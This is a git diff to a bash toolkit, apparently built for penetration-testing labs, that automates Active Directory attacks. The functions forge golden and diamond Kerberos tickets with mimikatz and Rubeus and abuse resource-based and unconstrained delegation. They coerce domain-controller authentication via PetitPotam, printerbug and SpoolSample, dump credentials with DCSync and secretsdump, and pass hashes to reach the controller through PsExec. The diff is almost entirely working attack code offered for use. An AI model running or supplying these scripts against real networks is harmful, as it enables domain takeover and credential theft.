@@ -42,23 +42,77 @@ perform_impacket_silverticket() {
 
 
 perform_golden_ticket_windows() {
-    target_username=krbtgt
-    if ! get_ntlm_hash_from_mimikatz_log_lsadump; then
-        echo "Failed to extract NTLM hash for $target_username."
-        return 1
-    fi
-    if [[ -z "$domain_sid" ]]; then
-        echo "Domain SID is not set, cannot create golden ticket."
-        return 1
-    fi
+    local target_dcsync_username=krbtgt
+    perform_dcsync_mimikatz
+    local hash_option=""
     if [[ -z "$ntlm_hash" ]]; then
-        echo "NTLM hash is not set, cannot create golden ticket."
+        echo "NTLM hash is not set. Assuming you have already created it in powershell as \$ntlm_hash variable"
+        hash_option="$ntlm_hash"
+    else
+        hash_option="$ntlm_hash"
+    fi
+    if [[ -z $target_domain_fqdn ]]; then
+        echo "Target domain FQDN must be set for golden ticket creation."
         return 1
     fi
-    get_mimikatz
-    get_psexec
+    echo "\$domain_sid = .\mimikatz.exe \"sid::lookup /name:$domain\" \"exit\" | Select-String 'SID ' | ForEach-Object {\$parts = \$_ -split ':'; \$parts[1].Trim() }"
     echo '.\mimikatz.exe "kerberos::purge" exit'
-    echo '.\mimikatz.exe "kerberos::golden /user:'$username' /domain:'$domain' /sid:'$domain_sid' /'$target_username':'$ntlm_hash' /ptt" exit'
+    local domain_sid_option
+    if [[ -z "$domain_sid" ]]; then
+        echo "Domain SID is not set. Assuming you have already created it in powershell as \$domain_sid variable"
+        domain_sid_option="\$domain_sid"
+    else
+        domain_sid_option="$domain_sid"
+    fi
+    if [[ -z $target_username ]]; then
+        echo "Target username must be set for golden ticket creation."
+        return 1
+    fi
+    echo '.\mimikatz.exe "kerberos::golden /user:'$target_username' /domain:'$target_domain_fqdn' /sid:'$domain_sid_option' /rc4:$ntlm_hash /ptt" exit'
+    echo '.\mimikatz.exe "kerberos::golden /user:'$target_username' /domain:'$target_domain_fqdn' /sid:'$domain_sid_option' /aes256:$aes256_hash /ptt" exit'
+    echo '.\mimikatz.exe "kerberos::golden /user:'$target_username' /domain:'$target_domain_fqdn' /sid:'$domain_sid_option' /'$target_dcsync_username':'$hash_option' /ptt" exit'
+}
+
+perform_diamond_ticket_windows() {
+    local target_dcsync_username=krbtgt
+    perform_dcsync_mimikatz
+    if [[ -z $target_ticket_username ]]; then
+        target_ticket_username="Administrator"
+        echo "Target ticket username is not set. Defaulting to Administrator."
+    fi
+    if [[ -z $target_ticket_userid ]]; then
+        target_ticket_userid="500"
+        echo "Target ticket user ID is not set. Defaulting to 500."
+    fi
+    if [[ -z $krbkey ]]; then
+        echo "krbkey is not set here. Assuming you created it via aes256_hash"
+        krbkey="\$aes256_hash"
+    fi    
+    if [[ -z $username ]] || [[ -z $password ]]; then
+        echo "Username and password must be set for diamond ticket creation."
+        return 1
+    fi
+    if [[ -z $target_groups ]]; then
+        target_groups="512,513"
+    fi
+    if [[ -z $target_service_name ]]; then
+        target_service_name="cifs/$target_dc.$target_domain_fqdn"
+    fi
+    local ticket_output_filename="diamond_ticket.txt"
+    echo ".\Rubeus.exe diamond /domain:$domain /user:$username /password:$password /dc:$target_dc.$target_domain_fqdn /enctype:AES256 /krbkey:$krbkey /ticketuser:$target_ticket_username /tickeruserid:$target_ticket_userid /group:$target_groups /nowrap > $ticket_output_filename"
+    echo "\$matched = \$false; \$counter = 0; Get-Content $ticket_output_filename | ForEach-Object { \
+        if (\$matched) {
+            \$counter++
+            if (\$counter -eq 4) {
+                \$_.Trim()
+            }
+        }
+        elseif ((\$_ -cmatch [regex]::Escape(\"Encrypting Modified TGT\"))) {
+            \$matched = \$true
+        }
+    } > $target_ticket_username.base64.kirbi.ticket"
+    echo "\$ticket = Get-Content $target_ticket_username.base64.kirbi.ticket"
+    echo ".\Rubeus.exe asktgs /ticket:\$ticket /service:$target_service_name /ptt"
 }
 
 perform_golden_ticket_linux() {
@@ -112,18 +166,20 @@ perform_gpo_abuse_linux() {
 }
 
 perform_rbcd_linux() {
+    download_powerview
+    echo "Get-DomainComputer | Get-ObjectAcl -ResolveGUIDs | Foreach-Object {\$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID \$_.SecurityIdentifier.value) -Force; \$_} | Where-Object { \$_.ActiveDirectoryRights -like '*GenericWrite*' }"
     if [[ -z "$controlled_computer_name" ]]; then
         echo "Assuming you don't have a controlled computer name"
     fi
     if [[ -z "$controlled_computer_pass" ]]; then
         echo "Assuming you don't have a controlled computer password"
     fi
-    if [[ -z "$domain" ]] || [[ -z "$username" ]]; then
-        echo "Domain, username, password must be set before running RBCD."
+    if [[ -z "$domain_fqdn" ]] || [[ -z "$rbcd_username" ]]; then
+        echo "Domain FQDN, rbcd_username, password must be set before running RBCD."
         return 1
     fi
-    if [[ -z "$password" ]] && [[ -z "$ntlm_hash" ]]; then
-        echo "Password or NTLM hash must be set before running RBCD."
+    if [[ -z "$rbcd_password" ]] && [[ -z "$rbcd_ntlm_hash" ]]; then
+        echo "rbcd_password or NTLM hash must be set before running RBCD."
         return 1
     fi
     if [[ -z "$target_computer" ]]; then
@@ -134,30 +190,56 @@ perform_rbcd_linux() {
         echo "DC IP address must be set before running RBCD."
         return 1
     fi
-    local credentials="$domain/$username"
-    if [[ ! -z "$password" ]]; then
-        credentials="$credentials:'$password'"
-    elif [[ ! -z "$ntlm_hash" ]]; then
-        credentials="$credentials -hashes :$ntlm_hash"
+    if [[ ! -z $hash_file ]]; then
+        echo "Found hash file: $hash_file"
+        echo "Going to reset it"
+        hash_file=""
     fi
+    local credentials="$domain_fqdn/$rbcd_username"
+    if [[ ! -z "$rbcd_password" ]]; then
+        credentials="$credentials:'$rbcd_password'"
+    elif [[ ! -z "$rbcd_ntlm_hash" ]]; then
+        credentials="$credentials -hashes :$rbcd_ntlm_hash"
+    fi
+    local command=""
     if [[ ! -z "$controlled_computer_name" ]] && [[ ! -z "$controlled_computer_pass" ]]; then
         echo "Using controlled computer name: $controlled_computer_name"
     else
         controlled_computer_name='ATTACKERSYSTEM$'
         controlled_computer_pass='Summer2018!'
-        addcomputer.py -computer-name "$controlled_computer_name" -computer-pass "$controlled_computer_pass" -dc-host $dc_ip -domain-netbios $domain $credentials
+        command="addcomputer.py -computer-name \"$controlled_computer_name\" -computer-pass \"$controlled_computer_pass\" -dc-host $dc_ip -domain-netbios $domain $credentials"
+        echo "Running command: $command"
+        eval "$command"
     fi
-    if [[ -z "$msdsspn" ]]; then
-        #allows us to use psexec
-        msdsspn="cifs/$target_computer.$domain"
+    if [[ ! -z "$msdsspn" ]]; then
+        target_spn=$msdsspn
     fi
-    rbcd.py -delegate-from "$controlled_computer_name" -delegate-to "$target_computer\$" -dc-ip "$dc_ip" -action 'write' $credentials
-    getST.py -spn "$msdsspn" -impersonate 'Administrator' -dc-ip "$dc_ip" "$domain/$controlled_computer_name:$controlled_computer_pass"
-    krb5="Administrator@$msdsspn@${domain^^}.ccache"
+    if [[ -z "$target_spn" ]]; then
+        target_spn=cifs/$target_computer.$domain_fqdn
+        echo "Using default target SPN: $target_spn"
+    fi
+    # rbcd.py -delegate-from "$controlled_computer_name" -delegate-to "$target_computer\$" -dc-ip "$dc_ip" -action 'write' $credentials
+    command="rbcd.py -delegate-from \"$controlled_computer_name\" -delegate-to \"$target_computer\$\" -dc-ip \"$dc_ip\" -action 'write' $credentials"
+    echo "Running command: $command"
+    eval "$command"
+    local username="$controlled_computer_name"
+    local password="$controlled_computer_pass"
+    if run_impacket_getST; then
+        echo "Successfully obtained ST ccache."
+    else
+        echo "Failed to obtain ST ccache."
+        return 1
+    fi
+    krb5="Administrator@$target_spn@${domain_fqdn^^}.ccache"
     krb5=$(echo "$krb5" | sed 's/\//_/g')
-    export KRB5CCNAME="$krb5"
-    echo "KRB5CCNAME set to $KRB5CCNAME"
-    target_ip=$target_computer.$target_domain
+    if [[ ! -f "$krb5" ]]; then
+        echo "Failed to find ST ccache: $krb5"
+        return 1
+    else
+        echo "Found ST ccache: $krb5"
+        KRB5CCNAME="$krb5"
+        target_ip=$target_computer.$domain_fqdn
+    fi
 
 }
 
@@ -408,4 +490,362 @@ perform_adcsesc1() {
     else
         echo "Ccache file already exists, skipping ticket generation."
     fi
+}
+
+download_coercer() {
+    local url="https://github.com/p0dalirius/Coercer/archive/refs/heads/master.zip"
+    if [[ ! -d "Coercer" ]]; then
+        wget -q -O master.zip $url
+        unzip -q master.zip
+        mv Coercer-master Coercer
+        rm master.zip
+    fi
+}
+
+download_krbrelayx() {
+    if [[ ! -d "krbrelayx" ]]; then
+        echo "Downloading krbrelayx repository..."
+        wget -q -O master.zip https://github.com/dirkjanm/krbrelayx/archive/refs/heads/master.zip
+        unzip -q master.zip
+        mv krbrelayx-master krbrelayx
+        rm master.zip
+    fi
+}
+
+perform_user_unconstrained_delegation() {
+    
+    if [[ -z "$username" ]] || [[ -z "$password" ]] || [[ -z "$domain" ]]; then
+        echo "username, password and domain must be set before running this function."
+        return 1
+    fi
+    if [[ -z "$kud_username" ]] || [[ -z "$kud_password" ]]; then
+        echo "kud_username and kud_password must be set before running this function."
+        return 1
+    fi
+    if [[ -z "$dc_ip" ]] || [[ -z "$dc_hostname" ]]; then
+        echo "dc_ip and dc_hostname must be set before running this function."
+        return 1
+    fi
+    echo "Adding the DC hostname and domain to the hosts file..."
+    add_host "$dc_hostname" "$dc_ip"
+    add_host "$domain" "$dc_ip"
+    if [[  ! -f "windows_hashgenerator.py" ]]; then
+        echo "Copying windows_hashgenerator.py..."
+        cp "$SCRIPTDIR/../python/windows_hashgenerator.py" .
+    fi
+    download_krbrelayx    
+    if [[ -z "$attacker_ip" ]]; then
+        attacker_ip=$(get_host_ip)
+    fi
+    if [[ -z $attacker_ip ]]; then
+        echo "Attacker IP must be set before running this function."
+        return 1
+    fi
+    pushd krbrelayx || exit 1
+    if pgrep -f "krbrelayx.py"; then
+        echo "krbrelayx is already running, please stop it first."
+    else
+        ./krbrelayx.py -s "${domain}$kud_username" -p $kud_password -dc-ip $dc_ip 
+        return 0
+    fi
+    ccache_file="$dc_hostname"'$@'$domain'_krbtgt@'$domain'.ccache'
+    echo "Checking for ccache file: $ccache_file"
+    if [[ -f $ccache_file ]]; then
+        echo "Exporting ccache file..."
+        export KRB5CCNAME=$(pwd)/$ccache_file
+        impacket-secretsdump -just-dc-user jeffadmin -no-pass -k $dc_hostname
+    else
+        python3 addspn.py -u "$domain\\$username" -p $password  --target-type samname -t "$kud_username" -s 'cifs/attacker.'$domain $dc_ip
+        python3 dnstool.py -u "$domain\\$username" -p $password -r "attacker.$domain" -a add -d "$attacker_ip" "$dc_ip"
+        python3 printerbug.py "$domain/$username:$password@$dc_hostname" "attacker.$domain"
+    fi
+    popd || exit 1
+}
+
+perform_unconstrained_delegation() {
+    local url="https://github.com/dirkjanm/krbrelayx/archive/refs/heads/master.zip"
+    download_git_masterzip "$url" "krbrelayx"
+    #fix_krbrelayx
+    pushd "krbrelayx" || return 1    
+    if [[ -z $target_hostname ]] ||  [[ -z $target_domain_fqdn ]] || [[ -z $target_dc ]]; then
+        echo "Target hostname, domain, FQDN domain, and DC must be set for unconstrained delegation."
+        popd || return 1
+        return 1
+    fi
+    if [[ -z $dc_ip ]]; then
+        echo "DC IP must be set for unconstrained delegation."
+        popd || return 1
+        return 1
+    fi
+    if [[ -z $dns_ip ]]; then
+        dns_ip=$dc_ip
+        echo "DNS IP not set, using DC IP as DNS IP."
+    fi
+    if [[ -z $attacker_hostname ]]; then
+        attacker_hostname="attacker"
+        echo "Attacker hostname not set, using default: $attacker_hostname"
+    fi
+    local target_domain="${target_domain_fqdn%%.*}"
+    target_ip=$target_hostname
+    run_impacket_secretsdump
+    local target_machine_local="$target_domain\\$target_hostname"
+    if [[ "$target_machine_local" == *'$' ]]; then
+        echo "Target machine local ends with a dollar sign: $target_machine_local"
+    else
+        target_machine_local="$target_machine_local\$"
+    fi
+    echo "Target machine local before uppercasing: $target_machine_local"
+    target_machine_local=${target_machine_local^^}
+    local target_machine_local=$(echo "$target_machine_local" | sed 's/\\/\\\\/g' | sed 's/\$/\\$/g')
+    echo "Looking for $target_machine_local in $hash_file.secrets"
+    ntlm_hash=$(cat "$hash_file.secrets" | grep "$target_machine_local"| tail -n 1 | awk -F':' '{print $2":"$3}')
+    if [[ -z $ntlm_hash ]]; then
+        echo "NTLM hash for $target_machine_local not found."
+        popd || return 1
+        return 1
+    fi
+    if [[ -z $host_ip ]]; then
+        host_ip=$(get_host_ip)
+    fi
+    if [[ -z $host_ip ]]; then
+        echo "Failed to determine host IP."
+        popd || return 1
+        return 1
+    fi
+    echo "Found NTLM hash: $ntlm_hash"
+    local command="python addspn.py -u $target_machine_local -p $ntlm_hash -s HOST/$attacker_hostname.$target_domain_fqdn -q $target_dc.$target_domain_fqdn"
+    echo "Running command: $command"
+    eval $command
+    command="python addspn.py -u $target_machine_local -p $ntlm_hash -s HOST/$attacker_hostname.$target_domain_fqdn $target_dc.$target_domain_fqdn --additional"
+    echo "Running command: $command"
+    eval $command
+    command="python dnstool.py -u $target_machine_local -p $ntlm_hash -r $attacker_hostname.$target_domain_fqdn -d $host_ip -dns-ip $dns_ip --action add $target_dc.$target_domain_fqdn"
+    echo "Running command: $command"
+    eval $command
+    command="python dnstool.py -u $target_machine_local -p $ntlm_hash -r $attacker_hostname.$target_domain_fqdn -d $host_ip -dns-ip $dns_ip --action query $target_dc.$target_domain_fqdn"
+    response=$(eval $command)
+    if [[ "$response" != *"Address:"* ]]; then
+        echo "DNS query failed"
+        echo "$response"
+        popd || return 1
+        return 1
+    fi
+    if [[ -z $aes_key_type ]]; then
+        aes_key_type="aes256"
+    fi
+    aes_key=$(cat "$hash_file.secrets" | grep "$target_machine_local"| grep "$aes_key_type" | awk -F':' '{print $3}')
+    echo "Found AES key: $aes_key"
+    command="python krbrelayx.py -aesKey $aes_key -debug"
+    if pgrep -f "krbrelayx.py" > /dev/null; then
+        echo "krbrelayx.py is already running"
+    else
+        echo "Running command: $command"
+        eval $command
+    fi
+    if [[ -z $coerce_method ]]; then
+        coerce_method="PetitPotam"
+    fi
+    ccache_filename="${target_dc^^}\$@${target_domain_fqdn^^}_krbtgt@${target_domain_fqdn^^}.ccache"
+    if [[ -f $ccache_filename ]]; then
+        echo "Found ccache file: $ccache_filename"
+    else
+        echo "ccache file not found: $ccache_filename. Going to coerce with $kud_options"
+        #command="netexec smb $target_dc.$target_domain_fqdn -u $target_machine_local -H $ntlm_hash -M coerce_plus -o LISTENER=$attacker_hostname.$target_domain_fqdn method=$coerce_method"
+        if [[ "$kud_options" == *"use_netexec"* ]]; then
+            target_machine_local=$(echo $target_machine_local | sed 's/.*\\\\//g')
+            command="netexec smb $target_dc.$target_domain_fqdn -u $target_machine_local -H $ntlm_hash -M coerce_plus -o LISTENER=$attacker_hostname.$target_domain_fqdn method=$coerce_method"
+        elif [[ "$kud_options" == *"use_coercer"* ]]; then
+            target_machine_local=$(echo $target_machine_local | sed 's/.*\\\\//g')
+            command="coercer coerce -u $target_machine_local --hashes $ntlm_hash -t $target_dc.$target_domain_fqdn -l $attacker_hostname.$target_domain_fqdn"
+        else
+            target_machine_local=$(echo $target_machine_local | sed 's/\\\\/\//g')
+            command="python printerbug.py -hashes $ntlm_hash $target_machine_local@$target_dc.$target_domain_fqdn $attacker_hostname.$target_domain_fqdn"
+        fi
+        echo "Running coercion command: $command"
+        eval $command
+    fi
+    if [[ ! -f $ccache_filename ]]; then
+        echo "ccache file still not found: $ccache_filename. Coercion might have failed."
+        popd || return 1
+        return 1
+    else
+        local KRB5CCNAME=$ccache_filename
+        echo "Using ccache file: $KRB5CCNAME"
+        local impacket_additional_options="-just-dc $target_dc"
+        target_ip="$dc_ip"
+        if [[ -f hashes.dcsync.$dc_ip.ntds ]]; then
+            echo "Found existing dcsync hash file: hashes.dcsync.$dc_ip.ntds"
+        else
+            run_impacket_dcsync
+        fi
+    fi
+    if [[ -f "hashes.dcsync.$dc_ip.ntds" ]]; then
+        ntlm_hash=$(cat "hashes.dcsync.$dc_ip.ntds" | grep "Administrator" | awk -F':' '{print $3":"$4}')
+        echo "NTLM hash for Administrator: $ntlm_hash"
+    fi
+    popd || return 1
+
+}
+
+download_coerce_poc() {
+    local coerce_poc='https://raw.githubusercontent.com/p0dalirius/windows-coerced-authentication-methods/refs/heads/master/methods/MS-RPRN%20-%20Print%20System%20Remote%20Protocol/65.%20Remote%20call%20to%20RpcRemoteFindFirstPrinterChangeNotificationEx%20(opnum%2065)/coerce_poc.py'
+    if [[ ! -f "coerce_poc.py" ]]; then
+        echo "Downloading MS-RPRN Coerce PoC..."
+        wget $coerce_poc -O coerce_poc.py    
+    fi
+    if [[ ! -f "coerce_poc.py" ]]; then
+        echo "Failed to download coerce_poc.py. Please check your internet connection."
+        return 1
+    fi
+}
+
+perform_ms_rprn() {
+
+    if ! download_coerce_poc; then
+        return 1
+    fi
+    if [[ -z "$domain" ]] || [[ -z "$username" ]] || [[ -z "$password" ]]; then
+        echo "Domain, username, and password must be set before running this function."
+        return 1
+    fi
+    if [[ -z "$responder_ip" ]] || [[ -z "$dc_ip" ]]; then
+        echo "Responder IP and DC IP must be set before running this function."
+        return 1
+    fi
+    python3 coerce_poc.py -d "$domain" -u "$username" -p "$password" "$responder_ip" "$dc_ip"
+}
+
+perform_machine_unconstrained_delegation() {
+
+    download_powerview
+    echo 'Get-DomainComputer -Unconstrained'
+    echo "nslookup $target_computer"
+    download_mimikatz
+    echo 'mimikatz.exe "privilege::debug" "sekurlsa::tickets" exit'
+
+}
+
+
+perform_unconstrained_delegation_windows_user() {
+    echo 'cd c:\windows\tasks'
+    download_powerview
+    echo 'Get-DomainComputer -Unconstrained'
+    echo 'Get-DomainComputer -Unconstrained | foreach-object { $_.name; $_.dnshostname; $_.useraccountcontrol}'
+    download_rubeus
+    echo '.\Rubeus.exe dump /nowrap'
+    echo 'net share'
+    echo 'icacls c:\shares\engineering'
+    echo 'login as james into client02'
+    echo '.\Rubeus.exe dump /nowrap'
+    if [[ -z $ticket_output_filename ]]; then
+        ticket_output_filename="tickets.out"
+    fi
+    echo ".\Rubeus.exe dump /nowrap > $ticket_output_filename"
+    if [[ -z $target_username ]]; then
+        echo "Target username is not set"
+        return 1
+    fi
+    if [[ -z $target_domain_fqdn ]]; then
+        echo "Target domain FQDN is not set"
+        return 1
+    fi
+    echo "\$matched = \$false; \$matched_servicename = \$false; \$counter = 0; Get-Content $ticket_output_filename | ForEach-Object { \
+        if (\$matched) {
+            \$counter++
+            if (\$counter -eq 10) {
+                \$_.Trim()
+            }
+        }
+        elseif (\$_ -cmatch \"ServiceName\s+:\s+(.+)\") {
+            \$service_name = \$matches[1]
+            if (\$service_name -eq \"krbtgt/${target_domain_fqdn^^}\") {
+                \$matched_servicename = \$true        
+            }
+            else {
+                \$matched_servicename = \$false
+            }
+        }
+        elseif (\$matched_servicename -and (\$_ -cmatch [regex]::Escape(\"$target_username\"))) {
+            \$matched = \$true
+        }
+    } > $target_username.base64.kirbi.ticket"
+    echo "\$ticket = get-content $target_username.base64.kirbi.ticket"
+    echo ".\Rubeus.exe ptt /ticket:\$ticket"
+}
+
+perform_unconstrained_delegation_windows() {
+    if [[ -z "$target_dc" ]]; then
+        echo "Target DC must be set for unconstrained delegation."
+        return 1
+    fi
+    if [[ -z "$target_hostname" ]]; then
+        echo "Target hostname must be set for unconstrained delegation."
+        return 1
+    fi
+    if [[ -z "$target_domain_fqdn" ]]; then
+        echo "Target domain FQDN must be set for unconstrained delegation."
+        return 1
+    fi
+    if [[ -z $domain ]]; then
+        echo "Domain must be set for unconstrained delegation."
+        return 1
+    fi
+    echo 'Check access to named pipe'
+    echo "dir \\\\$target_dc\pipe\spoolss"
+    echo "if (\$env:COMPUTERNAME -eq \"$target_hostname\") {" \
+         "Write-Host \"Hostname matches\" }" \
+         "else { " \
+         "Write-Host \"Hostname does not match. Make sure you are running on the correct host\" }"
+    download_rubeus
+    download_spoolsample
+    download_mimikatz    
+    if [[ -z "$ticket_output_filename" ]]; then
+        ticket_output_filename="tickets.out"
+        echo "Ticket output filename not set, using default: $ticket_output_filename"
+    fi
+    echo "./Rubeus.exe monitor /interval:5 /nowrap /filteruser:$target_dc\$ /consoleoutfile:$ticket_output_filename"
+    echo "./SpoolSample.exe $target_dc $target_hostname"
+    echo "\$matched = \$false; \$matched_servicename = \$false; \$counter = 0; Get-Content $ticket_output_filename | ForEach-Object { \
+        if (\$matched) {
+            \$counter++
+            if (\$counter -eq 2) {
+                \$_.Trim()
+            }
+        }
+        elseif (\$_ -cmatch \"User\s+:\s+(.+)\") {
+            \$user = \$matches[1]
+            if (\$user -eq \"${target_dc^^}\$@${target_domain_fqdn^^}\") {
+                \$user_matched = \$true        
+            }
+            else {
+                \$user_matched = \$false
+            }
+        }
+        elseif (\$user_matched -and (\$_ -cmatch [regex]::Escape(\"Base64EncodedTicket\"))) {
+                \$matched = \$true            
+        }
+    } > $target_dc.base64.kirbi.ticket"
+    echo "\$ticket = get-content $target_dc.base64.kirbi.ticket"
+    echo ".\\Rubeus.exe ptt /ticket:\$ticket"
+    if [[ -z $mimikatz_log ]]; then
+        mimikatz_log="mimikatz.log"
+        echo "Mimikatz log not set, using default: $mimikatz_log"
+    fi
+    if [[ -z $target_dcsync_username ]]; then
+        target_dcsync_username="krbtgt"
+        echo "Target username not set, using default: $target_dcsync_username"
+        perform_golden_ticket_windows
+    else
+        perform_dcsync_mimikatz
+        echo ".\\mimikatz.exe \"privilege::debug\" \"sekurlsa::pth /user:$target_dcsync_username /domain:$target_domain_fqdn /ntlm:\$ntlm_hash /run:powershell.exe\" \"exit\""
+    fi
+    download_psexec
+    echo ".\PsExec.exe -accepteula \\\\$target_dc cmd"
+
+}
+
+perform_constrained_delegation_linux() {
+    download_powerview    
+    echo "Get-DomainUser -TrustedToAuth | foreach-object { \$_.samaccountname; \$_.'msds-allowedtodelegateto'; \$_.useraccountcontrol }"
+    run_impacket_constrained_delegation
 }
